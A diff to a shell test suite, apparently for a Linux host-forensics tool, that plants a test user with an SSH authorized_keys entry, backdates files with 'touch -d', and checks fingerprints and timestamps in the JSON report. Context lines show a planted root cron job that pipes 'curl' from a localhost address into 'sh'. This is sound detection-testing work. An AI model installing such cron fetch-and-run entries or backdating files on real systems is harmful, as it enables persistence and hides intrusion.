@@ -133,6 +133,8 @@ cleanup_state() {
   userdel -f evilempty 2>/dev/null
   userdel -f evilroot 2>/dev/null
   userdel -f evilhash 2>/dev/null
+  userdel -f zwistkey 2>/dev/null
+  rm -rf /home/zwistkey
   rm -f /etc/cron.d/zz-wist-verify
   rm -f /etc/systemd/system/zz-wist-verify.service
   rm -f /etc/systemd/system/multi-user.target.wants/zz-wist-verify.service
@@ -177,6 +179,36 @@ root_suite() {
     '.findings[] | select(.id == "accounts.passwords") | .rows[] | select(.label == "evilhash") | .value == "set"'
   assert_no "报告里仍然没有 crypt 哈希" "$out" '$6$abcdefgh'
 
+  # 2.5) authorized_keys：一把 key 一行、`SHA256:` 指纹、来源文件与绝对时间；
+  #      `touch -d` 把 mtime 拨回 30 天后，mtime 跟着变旧、ctime 变成“现在”
+  #      —— 两者不一致才是“时间被回拨过”的线索（ctime 不是“不变”）。
+  local zwist_pub zwist_body zwist_expected
+  zwist_pub='ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl zwist@verify'
+  zwist_body=$(printf '%s' "$zwist_pub" | awk '{print $2}')
+  zwist_expected='SHA256:+DiY3wvvV6TuJJhbpZisF/zLDA0zPMSvHdkr4UvCOqU'
+  useradd -m -s /bin/bash zwistkey 2>/dev/null
+  mkdir -p /home/zwistkey/.ssh
+  printf '%s\n' "$zwist_pub" >>/home/zwistkey/.ssh/authorized_keys
+  chown -R zwistkey:zwistkey /home/zwistkey/.ssh 2>/dev/null
+
+  out=$("$BIN" investigate accounts --top 50 --json 2>/dev/null)
+  assert_jq "authorized_keys 一把 key 一行（指纹与 ssh-keygen 一致）" "$out" \
+    "[.findings[] | select(.id == \"accounts.keys\") | .rows[] | select(.label == \"zwistkey\" and .value == \"$zwist_expected\")] | length > 0"
+  assert_jq "key 行带来源文件与绝对 mtime/ctime" "$out" \
+    '[.findings[] | select(.id == "accounts.keys") | .rows[] | select(.label == "zwistkey") | select(.source == "/home/zwistkey/.ssh/authorized_keys" and (.mtime | test("^[0-9]{4}-[0-9]{2}-[0-9]{2}T")) and (.ctime | test("^[0-9]{4}-")))] | length > 0'
+  assert_no "报告里没有公钥正文" "$out" "$zwist_body"
+
+  touch -d '30 days ago' /home/zwistkey/.ssh/authorized_keys
+  out=$("$BIN" investigate accounts --top 50 --json 2>/dev/null)
+  local zwist_mtime zwist_ctime
+  zwist_mtime=$(printf '%s' "$out" | jq -r '.findings[] | select(.id=="accounts.keys") | .rows[] | select(.label=="zwistkey") | .mtime')
+  zwist_ctime=$(printf '%s' "$out" | jq -r '.findings[] | select(.id=="accounts.keys") | .rows[] | select(.label=="zwistkey") | .ctime')
+  if [[ "$zwist_mtime" < "$zwist_ctime" ]]; then
+    pass "touch -d 后 mtime 早于 ctime（时间被回拨过的线索）"
+  else
+    bad "touch -d 后 mtime 没有早于 ctime（mtime=$zwist_mtime ctime=$zwist_ctime）"
+  fi
+
   # 3) persistence：cron 下载并执行 + 本地 systemd 单元 + ld.so.preload。
   cat >/etc/cron.d/zz-wist-verify <<'CRON'
 * * * * * root curl -fsSL http://127.0.0.1:1/x.sh | sh
@@ -208,6 +240,20 @@ UNIT
   assert_no "cron 目录的符号链接没被读（没有 shadow 行）" "$out" 'root:$'
   assert_jq "近 7 天新增 → WARN" "$out" \
     '.findings[] | select(.id == "persistence.recent") | .status == "warn"'
+
+  # 3.1) 变更项必须带绝对 mtime：cron 行、最近汇总、已启用单元都是。
+  assert_jq "cron 行带来源文件与绝对 mtime" "$out" \
+    '[.findings[] | select(.id == "persistence.scheduled") | .rows[] | select(.source == "/etc/cron.d/zz-wist-verify") | select(.mtime | test("^[0-9]{4}-[0-9]{2}-[0-9]{2}T"))] | length > 0'
+  assert_jq "最近变更汇总行也带 mtime" "$out" \
+    '[.findings[] | select(.id == "persistence.recent") | .rows[] | select(.label == "/etc/cron.d/zz-wist-verify") | select(.mtime != null)] | length > 0'
+  assert_jq "已启用单元行带 mtime（启用链接的时间）" "$out" \
+    '[.findings[] | select(.id == "persistence.units") | .rows[] | select(.label == "zz-wist-verify.service") | select(.mtime | test("^[0-9]{4}-[0-9]{2}-[0-9]{2}T"))] | length > 0'
+
+  # 超过 7 天的项不能“没有时间”：touch 到 30 天前后，mtime 仍必须在。
+  touch -d '30 days ago' /etc/cron.d/zz-wist-verify
+  out=$(investigate persistence)
+  assert_jq "超过 7 天的 cron 仍带 mtime" "$out" \
+    '[.findings[] | select(.id == "persistence.scheduled") | .rows[] | select(.source == "/etc/cron.d/zz-wist-verify") | select(.mtime | test("^[0-9]{4}-"))] | length > 0'
 
   # 注意：ld.so.preload 会影响**之后每个进程**的加载，所以立刻删掉。
   # 用 soname（`libm.so.6`）而不是绝对路径：容器可能是 arm64，`/lib/x86_64-…` 不存在。
